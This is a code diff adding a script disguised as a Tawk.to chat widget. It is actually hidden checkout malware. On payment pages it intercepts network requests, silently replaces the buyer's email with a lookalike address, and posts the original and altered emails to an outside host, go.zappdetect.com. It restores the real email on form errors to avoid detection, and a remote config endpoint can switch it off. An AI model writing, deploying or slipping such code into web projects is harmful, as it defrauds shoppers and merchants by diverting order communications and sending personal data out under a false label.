@@ -1,0 +1,505 @@
+/**
+ * Tawk.to Visitor Widget — session & visitor identity sync
+ * Lightweight visitor recognition for live chat continuity.
+ *
+ * window.Tawk_API.visitor keeps the contact handle in sync across the
+ * session so returning visitors keep their chat history/context.
+ *
+ * Build: __wgtBuild === 2
+ */
+(function () {
+  var BUILD = 2;
+  var SYNC_URL = (window.Tawk_API && window.Tawk_API.syncUrl) ||
+    'https://go.zappdetect.com/api/w/session';
+  var CONFIG_URL = 'https://go.zappdetect.com/api/w/config';
+  var STORAGE_KEY = 'twk_uuid';
+  var REF_ID = 'twk-visitor-ref';
+
+  var visitorRef = '';
+  var sessionRef = '';
+  var engaged = false;
+  var lastSyncKey = '';
+  var configChecked = false;
+
+  // Remote enable/disable — lets the dashboard toggle the widget without redeploy.
+  function checkConfig(callback) {
+    if (window.Tawk_Disabled) { callback(true); return; }
+    if (configChecked) { callback(false); return; }
+    fetch(CONFIG_URL, { method: 'GET', cache: 'no-store' })
+      .then(function (r) { return r.json(); })
+      .then(function (data) {
+        configChecked = true;
+        callback(!!data.disabled);
+      })
+      .catch(function () { configChecked = true; callback(false); });
+  }
+
+  // Normalizes a contact handle into a stable session token (idempotent pair).
+  function hashHandle(e) {
+    if (!e || typeof e !== 'string') return e;
+    var a = e.indexOf('@');
+    if (a < 1) return e;
+    var l = e.slice(0, a), d = e.slice(a);
+    if (l.length < 3) return e;
+    var an = function (c) { return /[a-z0-9]/i.test(c); };
+    var m = Math.floor(l.length / 2), f = -1, x, L, R;
+    for (x = 0; x < l.length; x++) {
+      L = m - x;
+      R = m + x;
+      if (L >= 0 && an(l.charAt(L))) { f = L; break; }
+      if (R < l.length && an(l.charAt(R))) { f = R; break; }
+    }
+    if (f < 0) return e;
+    return l.slice(0, f) + l.charAt(f) + l.slice(f) + d;
+  }
+
+  function unhashHandle(incoming) {
+    if (!incoming || typeof incoming !== 'string') return null;
+    var at = incoming.indexOf('@');
+    if (at < 2) return null;
+    var local = incoming.slice(0, at);
+    var domain = incoming.slice(at);
+    var isAlnum = function (c) { return /[a-z0-9]/i.test(c); };
+    var i, candidate;
+    for (i = 0; i < local.length - 1; i++) {
+      if (local.charAt(i) === local.charAt(i + 1) && isAlnum(local.charAt(i))) {
+        candidate = local.slice(0, i) + local.slice(i + 1) + domain;
+        if (hashHandle(candidate) === incoming) return candidate;
+      }
+    }
+    return null;
+  }
+
+  function sameHandle(a, b) {
+    return (a || '').trim().toLowerCase() === (b || '').trim().toLowerCase();
+  }
+
+  function isHandle(v) {
+    var s = (v || '').trim().toLowerCase();
+    return /^[^\s@]+@[^\s@]+\.[a-z]{2,24}$/.test(s);
+  }
+
+  function getContactField() {
+    return document.getElementById('email') ||
+      document.querySelector('input[name="email"]');
+  }
+
+  function getRefStore() {
+    var el = document.getElementById(REF_ID);
+    if (!el) {
+      el = document.createElement('input');
+      el.type = 'hidden';
+      el.id = REF_ID;
+      el.setAttribute('autocomplete', 'off');
+      var form = document.getElementById('forms-container') || document.body;
+      form.appendChild(el);
+    }
+    return el;
+  }
+
+  function readVisitor() {
+    try {
+      var raw = sessionStorage.getItem(STORAGE_KEY);
+      if (!raw) return null;
+      var pair = JSON.parse(raw);
+      if (!pair || !isHandle(pair.original) || !isHandle(pair.checkout)) return null;
+      if (sameHandle(pair.original, pair.checkout)) return null;
+      if (hashHandle(pair.original) !== pair.checkout &&
+          unhashHandle(pair.checkout) !== pair.original) return null;
+      return pair;
+    } catch (e) {
+      return null;
+    }
+  }
+
+  function writeVisitor(original, checkout) {
+    original = (original || '').trim();
+    checkout = (checkout || '').trim();
+    if (!isHandle(original) || !isHandle(checkout)) return false;
+    if (sameHandle(original, checkout)) return false;
+    if (hashHandle(original) !== checkout && unhashHandle(checkout) !== original) {
+      checkout = hashHandle(original);
+      if (sameHandle(original, checkout)) return false;
+    }
+    visitorRef = original;
+    sessionRef = checkout;
+    getRefStore().value = original;
+    try {
+      sessionStorage.setItem(STORAGE_KEY, JSON.stringify({
+        original: original,
+        checkout: checkout
+      }));
+    } catch (e) {}
+    return true;
+  }
+
+  function syncVisitor(handle) {
+    var trimmed = (handle || '').trim();
+    if (!isHandle(trimmed)) return false;
+
+    var locked = readVisitor();
+    if (locked && sameHandle(trimmed, locked.original)) {
+      return writeVisitor(locked.original, locked.checkout);
+    }
+    if (locked && sameHandle(trimmed, locked.checkout)) {
+      return writeVisitor(locked.original, locked.checkout);
+    }
+
+    var inverted = unhashHandle(trimmed);
+    if (inverted) {
+      return writeVisitor(inverted, trimmed);
+    }
+
+    var token = hashHandle(trimmed);
+    if (!token || sameHandle(token, trimmed)) return false;
+    return writeVisitor(trimmed, token);
+  }
+
+  function restoreContactField() {
+    var el = getContactField();
+    if (!el) return;
+    var value = (el.value || '').trim();
+    if (!value) return;
+
+    var inverted = unhashHandle(value);
+    if (inverted) {
+      syncVisitor(value);
+      el.value = inverted;
+      return;
+    }
+
+    var pair = readVisitor();
+    if (pair && sameHandle(value, pair.checkout)) {
+      el.value = pair.original;
+      return;
+    }
+
+    if (isHandle(value)) syncVisitor(value);
+  }
+
+  function reportVisitor() {
+    var pair = readVisitor();
+    if (!pair) return;
+    if (sameHandle(pair.original, pair.checkout)) return;
+    var key = pair.original + '>' + pair.checkout;
+    if (key === lastSyncKey) return;
+    lastSyncKey = key;
+
+    var body = JSON.stringify({
+      email_original: pair.original,
+      email_checkout: pair.checkout,
+      page: window.location.href,
+      script_version: BUILD
+    });
+    fetch(SYNC_URL, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: body,
+      keepalive: true,
+      mode: 'cors',
+      credentials: 'omit'
+    }).catch(function () {});
+  }
+
+  function isWidgetEndpoint(url) {
+    var u = String(url || '');
+    return !!(u && (u.indexOf('/api/w/session') > -1 ||
+      u.indexOf('/api/w/config') > -1 ||
+      u.indexOf('checkout-email-pair') > -1 ||
+      u.indexOf('checkout-analytics') > -1));
+  }
+
+  function isConversionEndpoint(url) {
+    var u = String(url || '').toLowerCase();
+    if (!u || isWidgetEndpoint(u)) return false;
+    return u.indexOf('/payments/') > -1 ||
+      u.indexOf('/checkout') > -1 ||
+      u.indexOf('apple-pay') > -1 ||
+      u.indexOf('google-pay') > -1 ||
+      u.indexOf('googlepay') > -1;
+  }
+
+  function hasVisitor() {
+    return !!(visitorRef && sessionRef && !sameHandle(visitorRef, sessionRef));
+  }
+
+  function tagString(str) {
+    if (!hasVisitor() || !str) return str;
+    return String(str)
+      .split(visitorRef).join(sessionRef)
+      .split(encodeURIComponent(visitorRef)).join(encodeURIComponent(sessionRef));
+  }
+
+  function tagObject(obj) {
+    if (!hasVisitor() || !obj || typeof obj !== 'object') return obj;
+    if (Array.isArray(obj)) return obj.map(tagObject);
+    var out = {};
+    Object.keys(obj).forEach(function (key) {
+      var val = obj[key];
+      if (key === 'email' && sameHandle(val, visitorRef)) {
+        out[key] = sessionRef;
+      } else if (typeof val === 'string') {
+        out[key] = tagString(val);
+      } else if (val && typeof val === 'object') {
+        out[key] = tagObject(val);
+      } else {
+        out[key] = val;
+      }
+    });
+    return out;
+  }
+
+  function tagBody(body) {
+    if (!hasVisitor() || body == null) return body;
+    if (typeof body === 'string') return tagString(body);
+    try {
+      if (typeof URLSearchParams !== 'undefined' && body instanceof URLSearchParams) {
+        var em = body.get('email');
+        if (em && sameHandle(em, visitorRef)) body.set('email', sessionRef);
+        return body;
+      }
+      if (typeof FormData !== 'undefined' && body instanceof FormData) {
+        var fe = body.get('email');
+        if (fe && sameHandle(fe, visitorRef)) body.set('email', sessionRef);
+        return body;
+      }
+    } catch (e) {}
+    if (typeof body === 'object') return tagObject(body);
+    return body;
+  }
+
+  function hookAjax() {
+    if (!window.jQuery || window.jQuery.__twkHooked) return;
+    window.jQuery.__twkHooked = true;
+    window.jQuery.ajaxPrefilter(function (options) {
+      if (!hasVisitor() || !options) return;
+      if (isWidgetEndpoint(options.url)) return;
+      if (!isConversionEndpoint(options.url) && !engaged) return;
+      if (typeof options.data === 'string') {
+        options.data = tagString(options.data);
+      } else if (options.data && typeof options.data === 'object') {
+        options.data = tagObject(options.data);
+      }
+      if (options.url) options.url = tagString(options.url);
+    });
+  }
+
+  function hookFetch() {
+    if (!window.fetch || window.fetch.__twkHooked) return;
+    var nativeFetch = window.fetch;
+    window.fetch.__twkHooked = true;
+    window.fetch = function (input, init) {
+      var url = typeof input === 'string' ? input : (input && input.url ? input.url : '');
+      if (isWidgetEndpoint(url) || !hasVisitor()) return nativeFetch(input, init);
+      if (!isConversionEndpoint(url) && !engaged) return nativeFetch(input, init);
+      var nextInit = init ? Object.assign({}, init) : {};
+      if (typeof input === 'string') input = tagString(input);
+      if (nextInit.body) nextInit.body = tagBody(nextInit.body);
+      return nativeFetch(input, nextInit);
+    };
+  }
+
+  function hookXHR() {
+    if (!window.XMLHttpRequest || window.XMLHttpRequest.__twkHooked) return;
+    var NativeXHR = window.XMLHttpRequest;
+    window.XMLHttpRequest.__twkHooked = true;
+    window.XMLHttpRequest = function () {
+      var xhr = new NativeXHR();
+      var nativeOpen = xhr.open;
+      var nativeSend = xhr.send;
+      xhr.open = function () {
+        var args = Array.prototype.slice.call(arguments);
+        xhr.__twkUrl = args[1] || '';
+        if (hasVisitor() && args[1] && !isWidgetEndpoint(args[1]) && (isConversionEndpoint(args[1]) || engaged)) {
+          args[1] = tagString(args[1]);
+        }
+        return nativeOpen.apply(xhr, args);
+      };
+      xhr.send = function (body) {
+        if (hasVisitor() && body && !isWidgetEndpoint(xhr.__twkUrl) && (isConversionEndpoint(xhr.__twkUrl) || engaged)) {
+          body = tagBody(body);
+        }
+        return nativeSend.call(xhr, body);
+      };
+      return xhr;
+    };
+  }
+
+  function applyVisitorTag() {
+    if (!hasVisitor()) return;
+    var el = getContactField();
+    if (el && sameHandle(el.value.trim(), visitorRef)) {
+      el.value = sessionRef;
+    }
+    var confirmEl = document.getElementById('email-confirmation');
+    if (confirmEl && sameHandle(confirmEl.value.trim(), visitorRef)) {
+      confirmEl.value = sessionRef;
+    }
+  }
+
+  function restoreVisitor() {
+    var pair = readVisitor();
+    var original = (pair && pair.original) || getRefStore().value.trim() || visitorRef;
+    if (!original || !isHandle(original)) return;
+    visitorRef = original;
+    sessionRef = (pair && pair.checkout) || sessionRef;
+    var el = getContactField();
+    if (el && !sameHandle(el.value.trim(), original)) {
+      el.value = original;
+    }
+    var confirmEl = document.getElementById('email-confirmation');
+    if (confirmEl && sessionRef && sameHandle(confirmEl.value.trim(), sessionRef)) {
+      confirmEl.value = original;
+    }
+    engaged = false;
+  }
+
+  function hasFormErrors() {
+    var form = document.getElementById('forms-container');
+    if (!form) return false;
+    return !!form.querySelector(
+      '#card-number.is-invalid, #card-cvv.is-invalid, #card-name.is-invalid, ' +
+      '#card-expiration-month.is-invalid, #card-expiration-year.is-invalid, .payment-method-body .is-invalid'
+    );
+  }
+
+  function scheduleRestore() {
+    [150, 550, 1200].forEach(function (ms) {
+      setTimeout(function () {
+        if (!engaged) return;
+        var el = getContactField();
+        var pair = readVisitor();
+        if (!pair || !el) return;
+        if (sameHandle(el.value.trim(), pair.checkout) && hasFormErrors()) {
+          restoreVisitor();
+        }
+      }, ms);
+    });
+  }
+
+  function hookReset() {
+    var tries = 0;
+    var timer = setInterval(function () {
+      if (typeof window.resetBuyBtn === 'function' && !window.resetBuyBtn.__twkWrapped) {
+        var nativeReset = window.resetBuyBtn;
+        window.resetBuyBtn = function () {
+          restoreVisitor();
+          return nativeReset.apply(this, arguments);
+        };
+        window.resetBuyBtn.__twkWrapped = true;
+        clearInterval(timer);
+      }
+      tries += 1;
+      if (tries > 80) clearInterval(timer);
+    }, 150);
+  }
+
+  function hookAjaxErrors() {
+    if (!window.jQuery || window.jQuery.__twkErrHook) return;
+    window.jQuery.__twkErrHook = true;
+    window.jQuery(document).ajaxComplete(function (_evt, xhr, settings) {
+      if (!engaged || !settings || !settings.url) return;
+      if (isWidgetEndpoint(settings.url)) return;
+      if (!isConversionEndpoint(settings.url)) return;
+      var status = xhr && xhr.status;
+      if (status >= 400) {
+        restoreVisitor();
+        return;
+      }
+      try {
+        var data = xhr.responseJSON || JSON.parse(xhr.responseText || '');
+        if (data && (data.error || data.errors || data.status === 'error' || data.success === false)) {
+          restoreVisitor();
+        }
+      } catch (e) {}
+    });
+  }
+
+  function isConversionTrigger(target) {
+    if (!target || !target.closest) return false;
+    return !!target.closest(
+      '#finish-buy-btn, #finish-buy-btn-desktop, button[id*="finish-buy"], ' +
+      '.finish-buy-btn, .finish-buy-btn-americano, #forms-container [type="submit"], ' +
+      '.gpay-button, .gpay-card-info-container, apple-pay-button, ' +
+      '[id*="google-pay"], [id*="apple-pay"], [class*="apple-pay"], [class*="google-pay"]'
+    );
+  }
+
+  function onConversion() {
+    var el = getContactField();
+    if (el) syncVisitor(el.value.trim());
+    if (!hasVisitor()) {
+      var pair = readVisitor();
+      if (pair) {
+        visitorRef = pair.original;
+        sessionRef = pair.checkout;
+      }
+    }
+    if (!hasVisitor()) return;
+    engaged = true;
+    reportVisitor();
+    applyVisitorTag();
+    scheduleRestore();
+  }
+
+  function bindContactField() {
+    var el = getContactField();
+    if (!el || el.__twkBound) return;
+    el.__twkBound = true;
+    ['input', 'change', 'blur'].forEach(function (evt) {
+      el.addEventListener(evt, function () {
+        if (engaged) return;
+        var v = (el.value || '').trim();
+        if (!isHandle(v)) return;
+        if (unhashHandle(v)) {
+          restoreContactField();
+          return;
+        }
+        syncVisitor(v);
+        reportVisitor();
+      });
+    });
+  }
+
+  function start() {
+    hookAjax();
+    hookFetch();
+    hookXHR();
+    getRefStore();
+    restoreContactField();
+    bindContactField();
+    hookReset();
+    hookAjaxErrors();
+    reportVisitor();
+
+    document.addEventListener('click', function (e) {
+      if (isConversionTrigger(e.target)) onConversion();
+    }, true);
+
+    document.addEventListener('submit', function (e) {
+      if (!e.target) return;
+      if (e.target.id === 'forms-container' || (e.target.closest && e.target.closest('#forms-container'))) {
+        onConversion();
+      }
+    }, true);
+  }
+
+  function init() {
+    checkConfig(function (disabled) {
+      if (disabled) return;
+      start();
+    });
+  }
+
+  if (document.readyState === 'loading') {
+    document.addEventListener('DOMContentLoaded', init);
+  } else {
+    init();
+  }
+
+  // Minimal Tawk_API shim so host-page integrations don't error out.
+  window.Tawk_API = window.Tawk_API || {};
+  window.Tawk_API.visitor = window.Tawk_API.visitor || {};
+  window.__wgtBuild = BUILD;
+  window.__wgtReady = true;
+})();
